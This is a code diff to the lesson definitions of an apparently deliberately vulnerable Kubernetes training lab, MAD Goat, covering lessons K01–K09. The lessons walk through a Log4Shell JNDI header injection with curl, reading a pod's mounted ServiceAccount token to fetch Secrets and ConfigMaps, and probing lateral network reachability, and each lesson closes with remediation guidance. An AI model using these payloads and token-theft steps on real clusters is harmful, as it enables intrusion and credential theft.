@@ -3,8 +3,15 @@ export interface KubernetesLessonSpec {
   name: string;
   description: string;
   introduction: string;
-  challenge: string;
-  goal: string;
+  conceptImageAlt: string;
+  deploymentImageAlt: string;
+  cardImageAlt: string;
+  hint: string;
+  liveAssessment?: {
+    evidence: string;
+    instructions?: string;
+    submission: string;
+  };
   conclusion: string;
 }
 
@@ -13,124 +20,225 @@ export const kubernetesLessons: KubernetesLessonSpec[] = [
     code: 'K01',
     name: 'K01: Insecure Workload Configurations',
     description:
-      'See how a weak pod security context expands the impact of a compromise.',
+      'Use the unsafe Log4Shell workload to assess the impact of a privileged container.',
     introduction:
-      '<p>Workload security settings limit what a compromised container can do. MAD Goat deliberately runs its unsafe Log4Shell workload as a privileged container in vulnerable mode.</p>',
-    challenge:
-      '<p>Inspect the <code>mad4shell-unsafe</code> Deployment and compare <code>spec.template.spec.containers[].securityContext</code> with the hardened chart values. After confirming that the container is privileged, inspect the workload metadata and recover the planted honeypot flag.</p>',
-    goal: 'Submit the exact <code>MADGOAT{...}</code> flag recovered from the vulnerable Deployment annotation.',
+      'The MAD Goat unsafe Log4Shell service records the X-API-Version request header with Log4j 2.8.2. A successful lookup gives an attacker code execution in that service process. Its pod runs as root with privileged mode enabled, so K01 follows the full chain from application compromise to the container execution boundary.',
+    conceptImageAlt:
+      'A Log4Shell request reaches a vulnerable application process, which then runs with the permissions supplied by the pod security context.',
+    deploymentImageAlt:
+      'The public mad4shell-unsafe service logs the X-API-Version header. Its container runs as root with privileged mode enabled.',
+    cardImageAlt: 'Workload security shield',
+    hint: 'Compare the escalation setting and writable paths. The application still needs to write to its cache.',
+    liveAssessment: {
+      evidence:
+        'Use the cluster callback listener at lesson.default.svc.cluster.local:1389 with the unsafe service, then use Explore to compare the compromised workload’s security context with the restricted candidate.',
+      instructions: `<ol>
+        <li><p>The unsafe service logs the <code>X-API-Version</code> header. Use the cluster callback listener at <code>lesson.default.svc.cluster.local:1389</code>.</p>
+          <pre><code>curl -sS \\
+  -H 'X-API-Version: \${jndi:ldap://lesson.default.svc.cluster.local:1389/k01}' \\
+  http://madgoat.tech/api/goat4shell-unsafe/goatShell</code></pre>
+          <p>The unsafe service endpoint is <code>madgoat.tech</code> on port <code>80</code>. After the request, use Explore and check <code>observations.log4shellListener.callbackObserved</code>. A value of <code>true</code> shows that attacker-controlled input reached the vulnerable Log4j process.</p></li>
+        <li><p>In the shell from that exercise, inspect the compromised process without changing the cluster.</p>
+          <pre><code>id
+grep -E 'Cap(Prm|Eff)' /proc/1/status</code></pre>
+          <p>The unsafe pod runs as UID <code>0</code>. Its effective capabilities reflect the privileged container boundary.</p></li>
+        <li><p>Use Explore or the Deployment manifest to confirm <code>securityContext.privileged: true</code>.</p></li>
+      </ol>`,
+      submission: 'Submit the flag recovered from the compromised workload.',
+    },
     conclusion:
-      '<p>Running as a non-root user, disabling privilege escalation and making the root filesystem read-only reduce the impact of application compromise. Resource limits and avoiding privileged containers provide additional boundaries.</p>',
+      'Run the workload with only the privileges it needs. Keep the container root filesystem read-only and mount a writable volume for the cache. Verify a normal cache write and confirm that a write to the root filesystem is denied.',
   },
   {
     code: 'K02',
     name: 'K02: Overly Permissive Authorization',
     description:
-      'Use a workload identity to access a lab Secret it should not read.',
+      'Use the compromised workload token to inspect excessive Kubernetes API access.',
     introduction:
-      '<p>The vulnerable Helm chart binds the default ServiceAccount to broad permissions. A compromised workload can use its mounted token to query the Kubernetes API.</p>',
-    challenge:
-      '<p>Use the lesson workload identity to request the <code>mad-k02-proof</code> Secret from the Kubernetes API. The mounted token and CA certificate are under <code>/var/run/secrets/kubernetes.io/serviceaccount/</code>. Decode the returned data and identify the honeypot flag.</p>',
-    goal: 'Submit the exact <code>MADGOAT{...}</code> marker recovered from the Secret through the over-permissive workload identity.',
+      'After establishing the K01 Log4Shell foothold, inspect the unsafe pod’s mounted ServiceAccount token. A ServiceAccount gives a workload an identity and role-based access control determines which Kubernetes API operations that identity can perform. The lab deliberately grants the default identity excessive read access.',
+    conceptImageAlt:
+      'The ServiceAccount identifies the caller, the role defines allowed operations, and the binding connects them.',
+    deploymentImageAlt:
+      'The lesson Deployment uses the default ServiceAccount. The mad-secrets-reader-binding connects that account to the mad-secrets-reader Role.',
+    cardImageAlt: 'ServiceAccount and permission key',
+    hint: 'For each expected access decision, name the identity, operation, resource, and namespace.',
+    liveAssessment: {
+      evidence:
+        'From the K01 foothold, use the mounted token for a read-only Kubernetes API request. Then use Explore to compare the result with the intended workload permission.',
+      instructions: `<ol>
+        <li><p>From the unsafe pod shell, create references to its mounted token and CA certificate.</p>
+          <pre><code>TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
+CA=/var/run/secrets/kubernetes.io/serviceaccount/ca.crt</code></pre></li>
+        <li><p>Use that token for a read-only request to the K02 training Secret.</p>
+          <pre><code>curl -sS --cacert "$CA" \\
+  -H "Authorization: Bearer $TOKEN" \\
+  https://kubernetes.default.svc/api/v1/namespaces/default/secrets/mad-k02-proof</code></pre>
+          <p>Record the identity, verb, resource, and namespace. Do not modify the Secret.</p></li>
+        <li><p>Use Explore to obtain the training marker only after confirming the read.</p></li>
+      </ol>`,
+      submission: 'Submit the flag recovered from the training Secret.',
+    },
     conclusion:
-      '<p>Remove the cluster-admin binding and broad Secret permissions. Give each workload a dedicated ServiceAccount with only the API rights it needs; omit its token when it needs no Kubernetes API access.</p>',
+      'Give each workload a dedicated ServiceAccount. Scope the reporting workload’s permission to its required read and disable token automount for the background workload. Confirm that the required read works and that unrelated reads are denied after an upgrade.',
   },
   {
     code: 'K03',
     name: 'K03: Secrets Management Failures',
-    description: 'Find credentials exposed through a Kubernetes ConfigMap.',
+    description:
+      'Inspect configuration exposed from a compromised workload and plan a safe credential rotation.',
     introduction:
-      '<p>ConfigMaps are readable configuration objects. Credentials placed there can be exposed to anyone with ConfigMap access.</p>',
-    challenge:
-      '<p>Read the <code>env-lesson</code> ConfigMap and enumerate its keys. Treat <code>DB_PASSWORD</code> as exposed credential material. Find the planted honeypot flag in the ConfigMap data.</p>',
-    goal: 'Submit the exact <code>MADGOAT{...}</code> flag recovered from the exposed ConfigMap.',
+      'After establishing the K01 Log4Shell foothold, use the same mounted ServiceAccount token to inspect the lesson configuration. ConfigMaps hold ordinary settings, yet the lab deliberately places a database credential key next to a connection timeout. Two replicas use that credential, so remediation needs a coordinated replacement.',
+    conceptImageAlt:
+      'A ConfigMap stores the connection timeout and a Secret stores the database credential. The application has two replicas.',
+    deploymentImageAlt:
+      'The lesson Deployment imports env-lesson and connects to db-lesson. The ConfigMap includes a database password key and its value is redacted.',
+    cardImageAlt: 'Credential lock',
+    hint: 'Look for separate evidence that the new credential works and the old one has been revoked.',
+    liveAssessment: {
+      evidence:
+        'From the K01 foothold, read the ConfigMap through the Kubernetes API and record only the exposed key names. Use Explore for the training marker.',
+      instructions: `<ol>
+        <li><p>Reuse the mounted ServiceAccount token and CA certificate from K02.</p></li>
+        <li><p>Read the ConfigMap through the Kubernetes API.</p>
+          <pre><code>curl -sS --cacert "$CA" \\
+  -H "Authorization: Bearer $TOKEN" \\
+  https://kubernetes.default.svc/api/v1/namespaces/default/configmaps/env-lesson</code></pre>
+          <p>Identify <code>DB_PASSWORD</code> and ordinary settings such as connection configuration. Keep credential values out of notes and screenshots.</p></li>
+        <li><p>Use Explore to confirm that the credential key is exposed and recover the training marker.</p></li>
+      </ol>`,
+      submission: 'Submit the flag recovered from the exposed ConfigMap.',
+    },
     conclusion:
-      '<p>Move sensitive values out of ConfigMaps and inject them through narrowly accessible Secrets. A Secret is only one layer: RBAC, encryption at rest and rotation remain necessary.</p>',
+      'Store ordinary settings in ConfigMaps and restrict access to Secrets. When credential overlap is supported, verify every consumer on the replacement before revoking the old value. Check that the old value is rejected and review where historical copies could remain.',
   },
   {
     code: 'K04',
     name: 'K04: Lack of Policy Enforcement',
-    description: 'Show that admission allows a privileged lab pod.',
+    description:
+      'Decide which releases an approved-registry policy should admit.',
     introduction:
-      '<p>Admission policy is the cluster boundary that can reject insecure pod specifications before they run.</p>',
-    challenge:
-      '<p>Construct a disposable privileged Pod and submit it with <code>kubectl apply --dry-run=server</code>. Confirm admission accepts it without creating a Pod, then inspect the admission canary ConfigMap to recover the honeypot flag.</p>',
-    goal: 'Submit the exact <code>MADGOAT{...}</code> flag from the admission canary after proving the privileged dry run is accepted.',
+      'A release from a vendor registry went through despite a policy finding. An admission decision determines whether Kubernetes accepts a request. A report-only policy can record a violation while allowing the request. The team is moving to enforcement and has granted one temporary exception.',
+    conceptImageAlt:
+      'Report-only mode records violations, exceptions have a scope and expiry, and enforcement can deny a request.',
+    deploymentImageAlt:
+      'Minikube runs Kyverno with mad-goat-allow-all in Audit mode. K04 uses a recorded registry case to compare a finding, an admission decision, and an exception expiry.',
+    cardImageAlt: 'Admission policy checklist',
+    hint: 'Read the admission decision for the first rollout. Compare the exception expiry with the time of the second rollout.',
+    liveAssessment: {
+      evidence:
+        'Use a server-side dry run to see whether the current admission configuration accepts an insecure Pod specification. No Pod is created.',
+      instructions: `<ol>
+        <li><p>From the lab terminal, submit this disposable specification with server-side dry run.</p>
+          <pre><code>kubectl apply --dry-run=server -f - &lt;&lt;'EOF'
+apiVersion: v1
+kind: Pod
+metadata:
+  name: k04-admission-check
+spec:
+  restartPolicy: Never
+  containers:
+    - name: check
+      image: busybox:1.36
+      command: ["sh", "-c", "exit 0"]
+      securityContext:
+        privileged: true
+EOF</code></pre></li>
+        <li><p>Compare the accepted dry run with the recorded registry finding and admission decision in the case evidence.</p></li>
+        <li><p>Confirm the Pod does not exist after the check.</p>
+          <pre><code>kubectl get pod k04-admission-check --ignore-not-found</code></pre></li>
+      </ol>`,
+      submission: 'After the dry run, recover and submit the admission canary flag.',
+    },
     conclusion:
-      '<p>Enforce an appropriate Pod Security standard and use enforcement-mode policies for the workload controls you require.</p>',
+      'Check admission outcomes when rolling out an enforcement policy. A compliant release should still pass, and a violating release should be denied once its exception expires.',
   },
   {
     code: 'K05',
     name: 'K05: Missing Network Segmentation',
     description:
-      'Reach an internal service from a workload that has no reason to contact it.',
+      'Use the compromised workload to compare required service traffic with lateral reachability.',
     introduction:
-      '<p>Without effective NetworkPolicies, a foothold in one pod can communicate with unrelated internal services.</p>',
-    challenge:
-      '<p>From the lesson workload, test a TCP connection to <code>mad-keycloak:8080</code>. Inspect NetworkPolicies selecting the source and destination. After proving reachability, recover the honeypot flag from the Service metadata.</p>',
-    goal: 'Submit the exact <code>MADGOAT{...}</code> flag from the reachable Service annotation.',
+      'After establishing the K01 Log4Shell foothold, test the network paths available to that same workload. The application needs its database and DNS. It has no dependency on the identity service. A NetworkPolicy selects pods by label and controls incoming or outgoing connections.',
+    conceptImageAlt:
+      'Check source egress, the connection protocol and port, and destination ingress.',
+    deploymentImageAlt:
+      'The lesson Deployment needs db-lesson. Compare its observed identity service reachability with the destinations selected by mad-network.',
+    cardImageAlt: 'Network policy and connected workloads',
+    hint: 'Check the policy selectors at both ends of a connection and include DNS in your expected flows.',
+    liveAssessment: {
+      evidence:
+        'From the K01 foothold, test DNS and the identity-service route, then recover the flag from the reachable Service metadata.',
+      instructions: `<ol>
+        <li><p>From the unsafe pod shell, confirm name resolution for the required database and unrelated identity service.</p>
+          <pre><code>getent hosts db-lesson
+getent hosts mad-keycloak</code></pre></li>
+        <li><p>Make a read-only request to the identity service. A response shows that the compromised workload can reach an unrelated destination.</p>
+          <pre><code>curl -sS -o /dev/null -w '%{http_code}\\n' \\
+  http://mad-keycloak:8080/realms/MADGoat/.well-known/openid-configuration</code></pre></li>
+        <li><p>Read the reachable Service metadata with the mounted token and recover annotation <code>io.mad.flag/k05</code>. Record the source, destination, port, direction, and expected policy decision.</p></li>
+      </ol>`,
+      submission: 'Submit the flag recovered from the reachable service metadata.',
+    },
     conclusion:
-      '<p>Start with default deny and add specific ingress and egress allowances for required service paths. Verify that the application still works after applying them.</p>',
+      'Allow the traffic the application requires and verify both permitted and denied connections. Rerun those checks after changing workload labels, since labels determine which pods a policy selects.',
   },
   {
     code: 'K06',
     name: 'K06: Overly Exposed Components',
-    description: 'Discover a management dashboard exposed through ingress.',
-    introduction:
-      '<p>Management interfaces exposed through a public route give an attacker a direct view of cluster components.</p>',
-    challenge:
-      '<p>Inspect the Traefik <code>dashboard</code> IngressRoute and identify its public entry point, host rule, and service target. Recover the honeypot flag from the IngressRoute after confirming that the management route is exposed.</p>',
-    goal: 'Submit the exact <code>MADGOAT{...}</code> flag from the exposed dashboard route annotation.',
-    conclusion:
-      '<p>Keep component management interfaces off public ingress. Require authentication and network restrictions when operational access is necessary.</p>',
-  },
-  {
-    code: 'K07',
-    name: 'K07: Misconfigured Cluster Components',
-    description: 'Test whether the lab kubelet responds without credentials.',
-    introduction:
-      '<p>The kubelet API can reveal node workloads and must require authorization. The vulnerable Minikube mode deliberately enables anonymous access.</p>',
-    challenge:
-      '<p>Request the kubelet <code>/pods</code> endpoint without a token and inspect only the HTTP status. This lesson intentionally uses a status proof because the kubelet response contains workload data rather than a planted flag.</p>',
-    goal: 'Submit <code>200</code> if the anonymous request succeeds.',
-    conclusion:
-      '<p>Disable kubelet anonymous authentication and use webhook authorization. These settings belong to cluster bootstrap, not the application Helm chart.</p>',
-  },
-  {
-    code: 'K08',
-    name: 'K08: Cluster to Cloud Lateral Movement',
     description:
-      'Follow a simulated metadata credential path without real cloud credentials.',
+      'Keep the application public and restrict the dashboard to operators.',
     introduction:
-      '<p>A cloud workload may reach a metadata service and obtain credentials for a node identity. This Minikube lab uses a local simulator and fake credentials.</p>',
-    challenge:
-      '<p>From the lesson workload, request <code>http://mad-k08-metadata:8080/</code> and treat the response as a simulated cloud credential. Recover the honeypot flag from the simulator response.</p>',
-    goal: 'Submit the exact <code>MADGOAT{...}</code> flag returned by the metadata simulator.',
+      'A public application and an operator dashboard have different audiences. After a K01 application compromise, a publicly exposed management route gives the attacker an additional route to inspect. An ingress route connects a listener to a backend, and TLS protects traffic in transit. A separate access control checks whether a requester is authorized to use the dashboard.',
+    conceptImageAlt:
+      'A listener accepts traffic, a route matches requests and applies controls, and a backend serves the application or dashboard.',
+    deploymentImageAlt:
+      'The Traefik web listener serves separate webapp and dashboard routes. Review the dashboard route for operator access controls.',
+    cardImageAlt: 'Ingress routes and management boundary',
+    hint: 'Check where the route selects its backend and where it verifies the requester’s operator access.',
+    liveAssessment: {
+      evidence:
+        'From the unsafe pod or lab terminal, request the dashboard through the Traefik service, then recover the flag from the exposed route metadata.',
+      instructions: `<ol>
+        <li><p>Request the dashboard using the cluster’s public host rule.</p>
+          <pre><code>curl -i -H 'Host: madgoat.tech' \\
+  http://madgoat-traefik/dashboard/</code></pre></li>
+        <li><p>From the lab terminal, inspect the route configuration that exposes that backend.</p>
+          <pre><code>kubectl get ingressroute dashboard -o yaml</code></pre></li>
+        <li><p>Read the route metadata with the mounted token and recover annotation <code>io.mad.flag/k06</code>. Compare the dashboard route with the separate web application route.</p></li>
+      </ol>`,
+      submission: 'Submit the flag recovered from the exposed dashboard route.',
+    },
     conclusion:
-      '<p>Restrict metadata access, use workload-specific cloud identities and grant those identities only necessary permissions. No real cloud service is contacted in this lesson.</p>',
+      'Keep the dashboard on a route with operator access enforced. Verify that the public application works, an authorized operator can reach the dashboard, and a public request to the dashboard is denied.',
   },
   {
     code: 'K09',
     name: 'K09: Broken Authentication Mechanisms',
-    description: 'Compare the identities assigned to two Mad Goat workloads.',
+    description:
+      'Use the compromised workload token to show why shared identities prevent attribution.',
     introduction:
-      '<p>When every pod shares the default ServiceAccount, API activity cannot be attributed to a distinct workload identity.</p>',
-    challenge:
-      '<p>Inspect both the lesson and profile Deployments and compare their ServiceAccount names and token mounts. After confirming that both use <code>default</code>, recover the matching honeypot annotation from the Deployment metadata.</p>',
-    goal: 'Submit the exact <code>MADGOAT{...}</code> flag from the shared-identity Deployment annotations.',
+      'After establishing the K01 Log4Shell foothold, inspect the token mounted in that compromised pod. Two unrelated workloads share the namespace’s default ServiceAccount, so both present the same identity to the Kubernetes API. A pod template can name a dedicated ServiceAccount. An existing template that omits the field uses the namespace default.',
+    conceptImageAlt:
+      'The pod template selects a ServiceAccount, which identifies the workload in API audit records.',
+    deploymentImageAlt:
+      'The lesson and profile Deployments both use the default ServiceAccount, so their API caller identity is shared.',
+    cardImageAlt: 'Distinct workload identities',
+    hint: 'Check whether the template exists before drawing a conclusion from a missing ServiceAccount field.',
+    liveAssessment: {
+      evidence:
+        'From the K01 foothold, identify the mounted default ServiceAccount, then use Explore to compare the lesson and profile workloads.',
+      instructions: `<ol>
+        <li><p>Inspect the ServiceAccount identity mounted in the compromised pod.</p>
+          <pre><code>cat /var/run/secrets/kubernetes.io/serviceaccount/namespace
+ls /var/run/secrets/kubernetes.io/serviceaccount</code></pre></li>
+        <li><p>From the lab terminal, compare the two workload templates.</p>
+          <pre><code>kubectl get deployment lesson -o yaml
+kubectl get deployment profile -o yaml</code></pre></li>
+        <li><p>Use Explore to record the effective identities. Treat a missing template as unknown and an existing template without <code>serviceAccountName</code> as the namespace default.</p></li>
+      </ol>`,
+      submission: 'Submit the flag recovered from the shared workload identity metadata.',
+    },
     conclusion:
-      '<p>Assign distinct ServiceAccounts to workloads and disable token automount where no Kubernetes API access is needed.</p>',
-  },
-  {
-    code: 'K10',
-    name: 'K10: Inadequate Logging and Monitoring',
-    description: 'Show the absence of Kubernetes API audit logging in the lab.',
-    introduction:
-      '<p>Without an API audit policy, security-relevant Kubernetes actions may leave no durable audit record.</p>',
-    challenge:
-      '<p>Inspect the kube-apiserver command line and confirm whether an <code>--audit-policy-file</code> argument exists. Read the audit canary ConfigMap and recover its honeypot flag. The canary is a lab marker, not an audit record.</p>',
-    goal: 'Submit the exact <code>MADGOAT{...}</code> flag from the audit canary after proving that no audit policy is configured.',
-    conclusion:
-      '<p>Enable audit logging with a policy that captures sensitive operations, retain the records and verify that a canary action appears in them.</p>',
+      'Assign distinct ServiceAccounts and mount tokens only where needed. Verify which identity each running workload uses and confirm that permitted API activity appears under the expected identity in audit records.',
   },
 ];
